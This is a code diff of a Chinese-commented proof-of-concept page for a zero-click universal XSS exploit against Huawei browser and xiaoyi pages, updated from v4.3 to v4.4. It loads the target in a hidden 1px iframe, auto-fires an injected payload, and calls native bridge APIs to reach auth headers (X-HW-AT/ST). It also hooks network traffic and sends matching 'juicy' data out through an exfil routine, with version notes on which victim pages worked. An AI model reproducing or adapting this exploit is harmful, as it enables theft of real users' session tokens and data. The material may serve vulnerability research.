@@ -4,8 +4,8 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>加载中…</title>
-<link rel="preconnect" href="https://feeds-drcn.cloud.huawei.com.cn">
-<link rel="prefetch" href="https://xiaoyi.huawei.com/">
+<link rel="preconnect" href="https://xiaoyi.huawei.com">
+<link rel="prefetch" href="https://xiaoyi.huawei.com/s/ffcc052e8b">
 <style>
 body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14px}
 #ver{position:fixed;top:8px;left:8px;background:#333;color:#0f0;padding:4px 10px;border-radius:4px;font-size:13px;font-family:monospace;font-weight:bold}
@@ -13,10 +13,10 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 </style>
 </head>
 <body>
-<div id="ver">POC v4.3 单页零click</div>
+<div id="ver">POC v4.4 单页零click</div>
 <div id="st">初始化…</div>
 <!-- 隐藏iframe预热：victim响应预取+renderer孵化（原始100%形态核心） -->
-<iframe src="https://xiaoyi.huawei.com/" style="width:1px;height:1px;opacity:0.05"></iframe>
+<iframe src="https://xiaoyi.huawei.com/s/ffcc052e8b" style="width:1px;height:1px;opacity:0.05"></iframe>
 <p style="font-size:12px;color:#999">（若下方显示窗不足或自动触发失败，降级为手动单击下方链接）</p>
 <a id="go" href="#" style="font-size:22px">降级用：手动单击我</a>
 
@@ -24,22 +24,21 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 'use strict';
 
 /* =====================================================================
- * H-016 零click UXSS POC v4.1 —— 单页版（回归浏览器端侧.md原始100%形态）
- *   v4.0一发命中但invoke全废：campaign preview页的插件集(campaignSdk)
- *   未注册getPublicHttpHeader/getClientInfo（c=3=STATUS_ILLEGAL_
- *   ACCESS=action未注册）；account白名单拒（c=8）。这些API在newsfeed
- *   SDK的BrowserPlugin注册——landing页（信息流文章页）才有完整插件集。
- *   v4.1：victim换成landing news页→ph(X-HW-AT/ST)/ci可用。
- *   其余保持v4.0形态：轻量shell+iframe预热+auto-fire+同步click重试。
+ * H-016 零click UXSS POC v4.4 —— 单页版
+ *   v4.0: campaign victim一发命中（invoke c=8/c=3）
+ *   v4.1: landing victim（ph/ci被newsfeed版BrowserPlugin覆盖=c=3）
+ *   v4.2: origin数据+网络钩子（X-HW-AT/ST是native层注入，JS不可见）
+ *   v4.4: xiaoyi分享页victim（静态轻量）——xiaoyi在preset白名单
+ *   browser.*且无newsfeed插件覆盖→getPublicHttpHeader可调=AT/ST路径
  * ===================================================================== */
 
-var TARGET = 'https://xiaoyi.huawei.com/';
+var TARGET = 'https://xiaoyi.huawei.com/s/ffcc052e8b';
 
-/* 胜出分支：feeds-drcn落地→环境枚举+invoke（AT/ST路径）+三通道exfil */
+/* 胜出分支：huawei域落地→环境枚举+invoke+origin数据+网络钩子+三通道exfil */
 function WIN_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v4.3' + ' ' + location.href };
+  var R = { proof: 'P3@' + 'v4.4' + ' ' + location.href };
   try {
     var prev = localStorage.getItem('p3r');
     if (prev) { R.prev = prev.substring(0, 150); }
@@ -79,7 +78,7 @@ function WIN_PAYLOAD() {
       if (s.length > 60 && JUICY.test(s) && !window.__P3_X) {
         window.__P3_X = 1;
         exfil('x_' + id, line);
-        try { alert('[H-016 P3-EXFIL v4.3] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v4.4] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
       } else {
         R['spy_' + id] = line;
       }
@@ -100,14 +99,12 @@ function WIN_PAYLOAD() {
       };
     }
   } catch (e3) { R.spy = 'hwbr protected, skip'; }
-  /* 阶段2.5：origin数据收集+网络在途钩子（AT/ST真正所在=SDK自身API
-   * 调用携带的认证头；landing注册表内getOaid可用） */
   function juicyCheck(tag, line) {
     try {
       var s = String(line || '');
       if (s.length > 40 && JUICY.test(s)) {
         exfil('x_' + tag, s);
-        try { alert('[H-016 P3-EXFIL v4.3] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v4.4] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
       } else {
         R[tag] = s.substring(0, 500);
       }
@@ -177,14 +174,20 @@ function WIN_PAYLOAD() {
       R.hwbrowser_keys = ks.join(',').substring(0, 400);
     } catch (e7) { R.hwbrowser = 'ERR'; }
   }
-  try { alert('[H-016 P3-WIN v4.3] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
+  try { alert('[H-016 P3-WIN v4.4] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
   setTimeout(function () {
     try {
       var dump = JSON.stringify(R, null, 1).substring(0, 1800);
       try { localStorage.setItem('p3r', dump); } catch (e8) { }
-      alert('[H-016 P3-RESULT v4.3] ' + dump);
+      alert('[H-016 P3-RESULT v4.4] ' + dump);
     } catch (e) { }
   }, 1000);
+  setTimeout(function () {
+    try {
+      var dump2 = JSON.stringify(R, null, 1).substring(0, 1800);
+      try { localStorage.setItem('p3r', dump2); } catch (e9) { }
+    } catch (e) { }
+  }, 6000);
 }
 
 /* 失败分支：遥测+立即同步重发（原始形态：cadence=D≈260-280ms） */
